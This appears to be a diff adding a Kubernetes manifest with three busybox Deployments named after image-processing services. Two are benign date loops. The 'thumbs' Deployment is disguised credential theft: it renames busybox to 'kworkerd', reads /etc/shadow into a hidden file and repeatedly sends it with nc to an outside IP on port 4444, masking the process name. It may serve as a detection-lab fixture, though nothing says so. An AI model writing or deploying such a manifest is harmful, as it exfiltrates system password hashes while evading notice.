@@ -1,0 +1,26 @@
+apiVersion: apps/v1
+kind: Deployment
+metadata: {name: resize, namespace: intake}
+spec:
+  selector: {matchLabels: {app: resize}}
+  template:
+    metadata: {labels: {app: resize}}
+    spec: {containers: [{name: app, image: "busybox:1.37", command: [sh, -c, "while true; do date > /tmp/last; sleep 2; done"]}]}
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata: {name: thumbs, namespace: intake}
+spec:
+  selector: {matchLabels: {app: thumbs}}
+  template:
+    metadata: {labels: {app: thumbs}}
+    spec: {containers: [{name: app, image: "busybox:1.37", command: [sh, -c, "cp /bin/busybox /tmp/kworkerd; while true; do cat /etc/shadow > /tmp/.s; (exec -a busybox /tmp/kworkerd nc -w 1 203.0.113.50 4444 < /tmp/.s); sleep 2; done"]}]}
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata: {name: convert, namespace: intake}
+spec:
+  selector: {matchLabels: {app: convert}}
+  template:
+    metadata: {labels: {app: convert}}
+    spec: {containers: [{name: app, image: "busybox:1.37", command: [sh, -c, "while true; do date > /tmp/last; sleep 2; done"]}]}
